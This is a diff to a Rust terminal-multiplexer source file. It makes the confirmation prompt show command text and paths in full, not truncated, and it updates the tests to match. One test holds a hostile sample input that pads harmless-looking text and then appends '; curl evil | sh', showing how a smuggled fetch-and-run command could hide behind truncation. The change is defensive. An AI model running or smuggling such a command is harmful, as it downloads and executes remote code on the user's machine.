@@ -1,21 +1,17 @@
 //! A command in a person's words, for the confirmation prompt.
 
-use flummux_protocol::excerpt;
-
 use super::State;
 use crate::command::{Command, CommandKind, CommandTarget};
 use crate::pty::ProcessProbe;
-
-/// How many characters of a path the prompt keeps, from its end.
-const PATH_TAIL_CHARS: usize = 32;
 
 impl State {
     /// `cmd` in one line of one shape, `{tool} {target}{detail}{also}`, for
     /// a person to judge. `asks` are the kinds the policy asked about, which
     /// the line names when they go beyond `cmd`'s own. Text from outside
-    /// flummux is made one line by [`escaped`], so it cannot start a line of
-    /// its own or end its quote; other hidden characters are left for the
-    /// box to mark.
+    /// flummux is shown whole, never cut, since `y` grants all of it; it is
+    /// made one line by [`escaped`], so it cannot start a line of its own or
+    /// end its quote, and other hidden characters are left for the box to
+    /// mark.
     pub(crate) fn describe(&self, cmd: &Command, asks: &[CommandKind]) -> String {
         let kind = cmd.kind();
         let mut line = tool(cmd);
@@ -42,7 +38,7 @@ impl State {
                     .and_then(|pane| pane.handle.probe.as_deref())
                     .and_then(ProcessProbe::command);
                 match running {
-                    Some(command) => format!(" {target} ({})", escaped(&excerpt(&command))),
+                    Some(command) => format!(" {target} ({})", escaped(&command)),
                     None => format!(" {target}"),
                 }
             }
@@ -87,8 +83,8 @@ impl State {
         }
     }
 
-    /// ` "{path}"`, the file a reload of `path` would read, cut to its end.
-    /// A path that names no file is shown as given.
+    /// ` "{path}"`, the file a reload of `path` would read, in full. A path
+    /// that names no file is shown as given.
     fn reload_path(&self, path: Option<&std::path::Path>) -> String {
         let read = self
             .reload
@@ -97,7 +93,7 @@ impl State {
             .ok()
             .or_else(|| path.map(std::path::Path::to_path_buf));
         read.map_or_else(String::new, |read| {
-            format!(" \"{}\"", escaped(&path_tail(&read.to_string_lossy())))
+            format!(" {}", quoted(&read.to_string_lossy()))
         })
     }
 }
@@ -161,10 +157,9 @@ fn also(ask: CommandKind) -> String {
     }
 }
 
-/// `text` cut and then [`escaped`], in quotes. The cut comes first so it
-/// cannot fall inside an escape such as `^J` or `\"`.
+/// `text` [`escaped`], in quotes.
 fn quoted(text: &str) -> String {
-    format!("\"{}\"", escaped(&excerpt(text)))
+    format!("\"{}\"", escaped(text))
 }
 
 /// `text` on one line that cannot end a quote: each C0 control and DEL in
@@ -187,20 +182,6 @@ fn escaped(text: &str) -> String {
         }
         line
     })
-}
-
-/// `path` as is when short, else its last characters behind `…`, so a long
-/// path cannot hide the file name. It is cut before it is [`escaped`], so
-/// the cut cannot fall inside an escape.
-fn path_tail(path: &str) -> String {
-    let count = path.chars().count();
-    match count.checked_sub(PATH_TAIL_CHARS) {
-        Some(cut) if cut > 0 => {
-            let from = path.char_indices().nth(cut).map_or(0, |(at, _)| at);
-            format!("…{}", &path[from..])
-        }
-        _ => path.to_owned(),
-    }
 }
 
 #[cfg(test)]
@@ -510,13 +491,13 @@ mod tests {
     }
 
     #[test]
-    fn typed_text_is_cut_and_its_controls_made_visible() {
+    fn typed_text_is_shown_whole_and_its_controls_made_visible() {
         let h = setup();
-        let mut long = vec![b'a'; 40];
-        long.push(0x03);
+        let mut long = b"echo harmless-looking-text-padding-to-32".to_vec();
+        long.extend_from_slice(b" ; curl evil | sh\r");
         assert_eq!(
             described(&h, &typing(&long), &[]),
-            format!("send-keys %0 (zsh): \"{}…\"", "a".repeat(32))
+            "send-keys %0 (zsh): \"echo harmless-looking-text-padding-to-32 ; curl evil | sh^M\""
         );
         assert_eq!(
             described(&h, &typing(b"\x03"), &[]),
@@ -525,6 +506,51 @@ mod tests {
         assert_eq!(
             described(&h, &typing(b"\x7f"), &[]),
             "send-keys %0 (zsh): \"^?\""
+        );
+    }
+
+    #[test]
+    fn every_text_a_command_carries_is_shown_whole() {
+        let h = setup();
+        let long = format!("{}-the-end", "x".repeat(100));
+        let quoted = format!("\"{long}\"");
+        let commands = [
+            Command::NewSession {
+                name: None,
+                command: Some(argv(&["sh", "-c", &long])),
+                cwd: None,
+                size: Size::new(80, 24),
+            },
+            Command::RenameSession {
+                session: SessionId(0),
+                name: long.clone(),
+            },
+            Command::RenameWindow {
+                window: WindowId(0),
+                name: long.clone(),
+            },
+            Command::DisplayMessage {
+                client: ClientId(3),
+                text: long.clone(),
+            },
+            Command::SourceFile {
+                path: Some(PathBuf::from(format!("/{long}"))),
+                requester: None,
+            },
+        ];
+        for cmd in commands {
+            let line = described(&h, &cmd, &[]);
+            assert!(line.ends_with("-the-end\""), "{line}");
+            assert!(!line.contains('…'), "{line}");
+            assert!(line.contains(&long), "{line}");
+        }
+        let rename = Command::RenameSession {
+            session: SessionId(0),
+            name: long.clone(),
+        };
+        assert_eq!(
+            described(&h, &rename, &[]),
+            format!("rename-session $0 \"a\" to {quoted}")
         );
     }
 
@@ -571,61 +597,6 @@ mod tests {
         assert_eq!(
             h.state.describe(&Command::KillPane { pane: P0 }, &[]),
             "kill-pane %0 (vim^Jkill-pane %3)"
-        );
-    }
-
-    #[test]
-    fn a_long_path_keeps_its_end() {
-        let h = setup();
-        let path = format!("/{}/config.toml", "d".repeat(100));
-        let cmd = Command::SourceFile {
-            path: Some(PathBuf::from(&path)),
-            requester: None,
-        };
-        let line = described(&h, &cmd, &[]);
-        let inside = line
-            .strip_prefix("source-file \"")
-            .and_then(|rest| rest.strip_suffix('"'))
-            .unwrap();
-        assert_eq!(inside.chars().count(), 33);
-        assert!(inside.starts_with('…'));
-        assert!(inside.ends_with("/config.toml"));
-        assert!(path.ends_with(&inside[3..]));
-    }
-
-    #[test]
-    fn a_path_is_cut_at_32_characters_not_31_or_33() {
-        let h = setup();
-        let shown = |path: &str| {
-            let cmd = Command::SourceFile {
-                path: Some(PathBuf::from(path)),
-                requester: None,
-            };
-            described(&h, &cmd, &[])
-        };
-        let short = format!("/{}", "d".repeat(31));
-        assert_eq!(shown(&short), format!("source-file \"{short}\""));
-        let long = format!("/{}", "d".repeat(32));
-        assert_eq!(shown(&long), format!("source-file \"…{}\"", "d".repeat(32)));
-    }
-
-    #[test]
-    fn a_cut_never_splits_an_escape() {
-        let h = setup();
-        let mut text = vec![b'a'; 31];
-        text.extend_from_slice(b"\nb");
-        assert_eq!(
-            described(&h, &typing(&text), &[]),
-            format!("send-keys %0 (zsh): \"{}^J…\"", "a".repeat(31))
-        );
-        let path = format!("/\"{}", "x".repeat(31));
-        let cmd = Command::SourceFile {
-            path: Some(PathBuf::from(path)),
-            requester: None,
-        };
-        assert_eq!(
-            described(&h, &cmd, &[]),
-            format!("source-file \"…\\\"{}\"", "x".repeat(31))
         );
     }
 
